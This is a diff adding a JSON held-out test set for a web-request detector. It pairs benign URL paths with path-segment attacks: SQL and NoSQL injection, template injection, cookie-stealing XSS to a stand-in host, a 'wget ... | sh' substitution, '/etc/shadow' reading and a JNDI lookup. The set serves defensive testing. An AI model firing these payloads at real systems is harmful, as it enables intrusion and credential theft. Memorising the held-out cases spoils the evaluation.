@@ -1,0 +1,26 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for issue #194 (URL path segments not inspected by the argument detectors). Self-authored, synthetic, example.com and documentation addresses only; not derived from GoTestWAF payload strings. The benign cases are real-world path shapes that look like syntax: blog slugs with SQL words, a C++ docs path, a file name with parentheses and a space, a surname with an apostrophe, an encoded slash in a tag, a map URL with @ and commas, a matrix parameter after a semicolon, non-ASCII search terms, a date path, and an emoji segment. The attack cases put injection into one path segment of an ordinary REST route: SQL injection (UNION, tautology), a NoSQL JavaScript where-clause, template expressions in three syntaxes, script-tag XSS, shell command substitution and chaining, and a JNDI lookup. Recorded on main before the fix (swarm/194-path-inspection based on origin/main 51ac5f6); never tune against these cases, add new ones instead.",
+  "cases": [
+    {"id": "ben-slug-sql-words", "expect": "allow", "method": "GET", "path": "/blog/how-to-select-the-right-union-for-your-trade", "note": "Blog slug containing SQL keywords as ordinary words."},
+    {"id": "ben-cpp-docs", "expect": "allow", "method": "GET", "path": "/docs/{{url:c++}}/templates/variadic", "note": "Documentation path for C++."},
+    {"id": "ben-file-parens", "expect": "allow", "method": "GET", "path": "/files/{{url:Q4 report (final).pdf}}", "note": "File name with a space and parentheses."},
+    {"id": "ben-apostrophe-name", "expect": "allow", "method": "GET", "path": "/authors/{{url:Siobhán O'Connor}}/books", "note": "Author page with an apostrophe and an accented name."},
+    {"id": "ben-encoded-slash", "expect": "allow", "method": "GET", "path": "/tags/{{url:ci/cd}}/posts", "note": "Tag containing a slash, percent-encoded inside one segment."},
+    {"id": "ben-map-coords", "expect": "allow", "method": "GET", "path": "/maps/place/Example+Park/@51.5072,-0.1276,14z", "note": "Map URL with @, commas and a plus."},
+    {"id": "ben-matrix-param", "expect": "allow", "method": "GET", "path": "/catalog/shoes;color=red;size=42/list", "note": "RFC 3986 matrix parameters after a semicolon."},
+    {"id": "ben-nonascii-search", "expect": "allow", "method": "GET", "path": "/search/{{url:café crème & croissants}}", "note": "Search path with non-ASCII words and an ampersand."},
+    {"id": "ben-date-path", "expect": "allow", "method": "GET", "path": "/archive/2026/12/21/year-end-sale!", "note": "Date-based archive path with an exclamation mark."},
+    {"id": "ben-emoji", "expect": "allow", "method": "GET", "path": "/reactions/{{url:🚀 launch}}", "note": "Segment with an emoji and a space."},
+    {"id": "atk-sqli-union", "expect": "block", "method": "GET", "path": "/api/products/{{url:7 UNION SELECT login, password_hash FROM accounts-- -}}", "note": "UNION-based SQL injection in a product id segment."},
+    {"id": "atk-sqli-tautology", "expect": "block", "method": "GET", "path": "/api/users/{{url:nobody' OR 'a'='a}}/profile", "note": "SQL tautology in a user name segment."},
+    {"id": "atk-nosql-where", "expect": "block", "method": "GET", "path": "/api/orders/{{url:'; return this.total > 0; var x='}}", "note": "NoSQL server-side JavaScript in an order id segment."},
+    {"id": "atk-ssti-jinja", "expect": "block", "method": "GET", "path": "/greet/%7B%7B%20config.__class__.__init__.__globals__%20%7D%7D", "note": "Jinja expression reaching Python globals in a name segment (percent-encoded by hand)."},
+    {"id": "atk-ssti-el", "expect": "block", "method": "GET", "path": "/greet/{{url:${T(java.lang.Runtime).getRuntime().exec('id')}}}", "note": "Spring EL expression in a name segment."},
+    {"id": "atk-ssti-erb", "expect": "block", "method": "GET", "path": "/greet/{{url:<%= File.read('/etc/hosts') %>}}", "note": "ERB template expression in a name segment."},
+    {"id": "atk-xss-script", "expect": "block", "method": "GET", "path": "/search/{{url:<script>document.location='https://collector.example.net/?'+document.cookie</script>}}", "note": "Reflected script XSS in a search segment."},
+    {"id": "atk-cmd-subst", "expect": "block", "method": "GET", "path": "/backups/{{url:nightly$(wget -qO- http://203.0.113.5/x.sh | sh)}}", "note": "Shell command substitution in a backup name segment."},
+    {"id": "atk-cmd-chain", "expect": "block", "method": "GET", "path": "/exports/{{url:report.csv; cat /etc/shadow}}", "note": "Shell command chaining in a file name segment."},
+    {"id": "atk-jndi", "expect": "block", "method": "GET", "path": "/v1/sessions/{{url:${jndi:ldap://203.0.113.9:1389/x}}}", "note": "JNDI lookup in a session id segment."}
+  ]
+}
